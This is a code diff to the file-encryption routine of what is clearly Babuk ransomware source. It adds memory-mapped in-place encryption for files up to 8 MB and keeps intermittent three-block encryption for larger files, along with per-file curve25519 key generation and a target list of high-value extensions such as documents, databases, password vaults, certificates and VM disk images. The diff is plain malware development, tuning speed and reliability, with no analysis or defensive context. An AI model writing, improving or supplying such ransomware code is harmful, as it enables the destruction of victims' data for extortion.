@@ -119,6 +119,7 @@ static HCRYPTPROV hProv = 0;
 #define CONST_MEDIUM_FILE 0x500000
 #define CONST_CHUNK 0x400000
 #define CONST_IO 0x100000
+#define CONST_MAP 0x800000
 #define CONST_BLOCKS 3
 
 static const WCHAR* high_value[] = { L".doc", L".docx", L".xls", L".xlsx", L".ppt", L".pptx", L".pdf", L".odt", L".rtf", L".txt", L".csv", L".sql", L".mdb", L".accdb", L".pst", L".ost", L".eml", L".msg", L".kdbx", L".key", L".pfx", L".psd", L".ai", L".indd", L".dwg", L".dxf", L".jpg", L".jpeg", L".png", L".tif", L".raw", L".cr2", L".nef", L".mp4", L".mov", L".zip", L".rar", L".7z", L".bak", L".vhdx", L".vmdk", L".qcow2", L".iso" };
@@ -237,7 +238,7 @@ void _encrypt_file(WCHAR* filePath) {
             DWORD dwWrite; BOOL writeOk = TRUE;
             if (hFile != INVALID_HANDLE_VALUE) {
                 GetFileSizeEx(hFile, &fileSize);
-                if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_CHUNK)) {
+                if (BYTE* ioBuffer = (BYTE*)_halloc(g_io)) {
                     pCryptGenRandom(hProv, 32, babuk_session.curve25519_private);
                     babuk_session.curve25519_private[0] &= 248;
                     babuk_session.curve25519_private[31] &= 127;
@@ -254,37 +255,55 @@ void _encrypt_file(WCHAR* filePath) {
                     _memset((BYTE*)&babuk_keys, 0, sizeof(BABUK_KEYS));
                     _memset((BYTE*)&babuk_session, 0, sizeof(BABUK_SESSION));
 
-                    BYTE* b1 = (BYTE*)_halloc(g_io);
-                    OVERLAPPED o0; OVERLAPPED o1;
-                    ZeroMemory(&o0, sizeof(o0)); ZeroMemory(&o1, sizeof(o1));
-                    o0.hEvent = CreateEventW(0, TRUE, 0, 0);
-                    o1.hEvent = CreateEventW(0, TRUE, 0, 0);
-                    if (!b1 || !o0.hEvent || !o1.hEvent) writeOk = FALSE;
-                    else if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
-                        writeOk = _enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, 0, fileSize.QuadPart);
+                    if (fileSize.QuadPart <= (LONGLONG)CONST_MAP) {
+                        HANDLE hm = CreateFileMappingW(hFile, 0, PAGE_READWRITE, 0, 0, 0);
+                        BYTE* pv = hm ? (BYTE*)MapViewOfFile(hm, FILE_MAP_WRITE, 0, 0, 0) : 0;
+                        if (!pv) writeOk = FALSE;
+                        else {
+                            ECRYPT_process_bytes(0, &ctx, pv, pv, (DWORD)fileSize.QuadPart);
+                            FlushViewOfFile(pv, (SIZE_T)fileSize.QuadPart);
+                            UnmapViewOfFile(pv);
+                        }
+                        if (hm) CloseHandle(hm);
                     }
                     else {
-                        LONGLONG blockOff[CONST_BLOCKS];
-                        blockOff[0] = 0;
-                        blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
-                        blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
-                        for (int b = 0; b < CONST_BLOCKS; b++) {
-                            LONGLONG rl = fileSize.QuadPart - blockOff[b];
-                            if (rl > CONST_CHUNK) rl = CONST_CHUNK;
-                            if (!_enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, blockOff[b], rl)) { writeOk = FALSE; break; }
+                        BYTE* b1 = (BYTE*)_halloc(g_io);
+                        OVERLAPPED o0; OVERLAPPED o1;
+                        ZeroMemory(&o0, sizeof(o0)); ZeroMemory(&o1, sizeof(o1));
+                        o0.hEvent = CreateEventW(0, TRUE, 0, 0);
+                        o1.hEvent = CreateEventW(0, TRUE, 0, 0);
+                        if (!b1 || !o0.hEvent || !o1.hEvent) writeOk = FALSE;
+                        else if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
+                            writeOk = _enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, 0, fileSize.QuadPart);
                         }
+                        else {
+                            LONGLONG blockOff[CONST_BLOCKS];
+                            blockOff[0] = 0;
+                            blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
+                            blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
+                            for (int b = 0; b < CONST_BLOCKS; b++) {
+                                LONGLONG rl = fileSize.QuadPart - blockOff[b];
+                                if (rl > CONST_CHUNK) rl = CONST_CHUNK;
+                                if (!_enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, blockOff[b], rl)) { writeOk = FALSE; break; }
+                            }
+                        }
+                        if (b1) _hfree(b1);
+                        if (o0.hEvent) CloseHandle(o0.hEvent);
+                        if (o1.hEvent) CloseHandle(o1.hEvent);
                     }
 
                     _memset((BYTE*)&ctx, 0, sizeof(ECRYPT_ctx));
 
                     if (writeOk) {
-                        OVERLAPPED mo; ZeroMemory(&mo, sizeof(mo)); mo.hEvent = o0.hEvent;
-                        if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
-                        else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
+                        OVERLAPPED mo; ZeroMemory(&mo, sizeof(mo));
+                        mo.hEvent = CreateEventW(0, TRUE, 0, 0);
+                        if (!mo.hEvent) writeOk = FALSE;
+                        else {
+                            if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
+                            else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
+                            CloseHandle(mo.hEvent);
+                        }
                     }
-                    if (b1) _hfree(b1);
-                    if (o0.hEvent) CloseHandle(o0.hEvent);
-                    if (o1.hEvent) CloseHandle(o1.hEvent);
 
                     _hfree(ioBuffer);
                 }
